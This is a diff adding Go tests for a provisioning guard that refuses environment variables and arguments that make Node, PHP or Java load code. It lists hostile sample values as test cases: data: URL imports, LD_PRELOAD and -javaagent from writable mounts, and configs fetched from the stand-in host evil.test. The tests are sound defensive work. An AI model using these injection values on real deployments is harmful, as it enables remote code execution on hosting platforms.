@@ -1,0 +1,113 @@
+package abuse
+
+import (
+	"context"
+	"errors"
+	"testing"
+
+	"github.com/excalibase/provisioning-poc/internal/features"
+)
+
+func argsApp(args []string, env map[string]string, opaque []string, mounts ...string) AppSubject {
+	return AppSubject{
+		ProjectID: "p1", AppID: "a1", Name: "svc", Image: "node:20-slim", Surface: "create",
+		EnvValues: env, OpaqueEnv: opaque, Args: args, DiskMounts: mounts,
+	}
+}
+
+func TestAppGuard_RefusesEnvExpandedIntoArgs(t *testing.T) {
+	guard := NewAppGuard(features.NewStatic(), &recordedAudit{})
+	payload := "--import=data:text/javascript,x"
+	refused := map[string]AppSubject{
+		"literal in args":      argsApp([]string{"node", "$(A)", "server.js"}, map[string]string{"A": payload}, nil),
+		"literal after flag":   argsApp([]string{"node", "--import", "$(A)", "server.js"}, map[string]string{"A": "data:text/javascript,x"}, nil),
+		"joined to the flag":   argsApp([]string{"node", "--import=$(A)", "server.js"}, map[string]string{"A": "data:text/javascript,x"}, nil),
+		"in the pre-deploy":    {Image: "node:20", EnvValues: map[string]string{"A": payload}, PreDeploy: []string{"node", "$(A)"}},
+		"secret in args":       argsApp([]string{"node", "$(A)", "server.js"}, nil, []string{"A"}),
+		"reference in args":    argsApp([]string{"$(A)"}, map[string]string{"B": "x"}, []string{"A"}),
+		"written path expands": argsApp([]string{"node", "--require=$(A)"}, map[string]string{"A": "/tmp/x.js"}, nil),
+	}
+	for name, subject := range refused {
+		if err := guard.Check(context.Background(), subject); !errors.Is(err, ErrEnvLoadsCode) {
+			t.Errorf("%s: err = %v, want a code-load refusal", name, err)
+		}
+	}
+	allowed := map[string]AppSubject{
+		"plain value":       argsApp([]string{"node", "server.js", "--port=$(PORT)"}, map[string]string{"PORT": "8080"}, nil),
+		"unknown reference": argsApp([]string{"sh", "-c", "echo $(HOME) && node server.js"}, nil, nil),
+		"image path":        argsApp([]string{"node", "--import", "$(REG)"}, map[string]string{"REG": "./register.mjs"}, nil),
+	}
+	for name, subject := range allowed {
+		if err := guard.Check(context.Background(), subject); err != nil {
+			t.Errorf("%s: %v", name, err)
+		}
+	}
+}
+
+func TestAppGuard_WritablePathsIncludeRunCacheAndDiskMounts(t *testing.T) {
+	guard := NewAppGuard(features.NewStatic(), &recordedAudit{})
+	for name, subject := range map[string]AppSubject{
+		"var run":      argsApp([]string{"node", "--require=/var/run/x.js"}, nil, nil),
+		"var cache":    argsApp([]string{"node", "--require=/var/cache/x.js"}, nil, nil),
+		"disk mount":   argsApp([]string{"node", "--require=/data/x.js"}, nil, nil, "/data"),
+		"disk in env":  {Image: "x", EnvValues: map[string]string{"NODE_OPTIONS": "--require=/data/sub/x.js"}, DiskMounts: []string{"/data/"}},
+		"disk preload": {Image: "x", EnvValues: map[string]string{"LD_PRELOAD": "/mnt/vol/x.so"}, DiskMounts: []string{"/mnt/vol"}},
+		"java agent":   argsApp([]string{"java", "-javaagent:/data/a.jar", "-jar", "app.jar"}, nil, nil, "/data"),
+	} {
+		if err := guard.Check(context.Background(), subject); !errors.Is(err, ErrEnvLoadsCode) {
+			t.Errorf("%s: err = %v, want a code-load refusal", name, err)
+		}
+	}
+	for name, subject := range map[string]AppSubject{
+		"no disk":        argsApp([]string{"node", "--require=/data/x.js"}, nil, nil),
+		"sibling prefix": argsApp([]string{"node", "--require=/database/x.js"}, nil, nil, "/data"),
+		"image path":     argsApp([]string{"node", "--require=/app/x.js"}, nil, nil, "/data"),
+	} {
+		if err := guard.Check(context.Background(), subject); err != nil {
+			t.Errorf("%s: %v", name, err)
+		}
+	}
+}
+
+func TestLoadsCode_NamesAndFlagsOfTheThirdReview(t *testing.T) {
+	for _, c := range []struct{ name, value string }{
+		{"NODE_OPTIONS", "--openssl-config=/tmp/o.cnf"},
+		{"NODE_OPTIONS", "--openssl-config=https://evil.test/o.cnf"},
+		{"NODE_OPTIONS", "--env-file=/tmp/e"},
+		{"NODE_OPTIONS", "--env-file=data:x"},
+		{"PHP_INI_SCAN_DIR", "/tmp/ini"},
+		{"PHP_INI_SCAN_DIR", "/app/ini:/tmp/ini"},
+		{"LOGGING_CONFIG", "https://evil.test/logback.xml"},
+		{"LOGGING_CONFIG", "/tmp/logback.xml"},
+		{"JAVA_TOOL_OPTIONS", "-Dlogging.config=http://evil.test/l.xml"},
+	} {
+		if !LoadsCode(c.name, c.value) {
+			t.Errorf("%s=%q should be refused", c.name, c.value)
+		}
+	}
+	for _, c := range []struct{ name, value string }{
+		{"PHP_INI_SCAN_DIR", "/app/ini"},
+		{"LOGGING_CONFIG", "/app/logback.xml"},
+		{"NODE_OPTIONS", "--env-file=.env"},
+	} {
+		if LoadsCode(c.name, c.value) {
+			t.Errorf("%s=%q is in the image and must pass", c.name, c.value)
+		}
+	}
+	for _, args := range [][]string{
+		{"node", "--openssl-config=/tmp/o.cnf", "server.js"},
+		{"node", "--env-file", "/tmp/e", "server.js"},
+		{"java", "-jar", "app.jar", "--logging.config=https://evil.test/l.xml"},
+		{"java", "-Dlogging.config=/tmp/l.xml", "-jar", "app.jar"},
+	} {
+		if !CommandLoadsCode(args) {
+			t.Errorf("%v should be refused", args)
+		}
+	}
+	if CommandLoadsCode([]string{"java", "-jar", "app.jar", "--logging.config=/app/l.xml"}) {
+		t.Error("an in-image logging config must pass")
+	}
+	if len(OpaqueCodeVariables([]string{"PHP_INI_SCAN_DIR", "LOGGING_CONFIG"})) != 2 {
+		t.Error("the new names are refused from a secret too")
+	}
+}
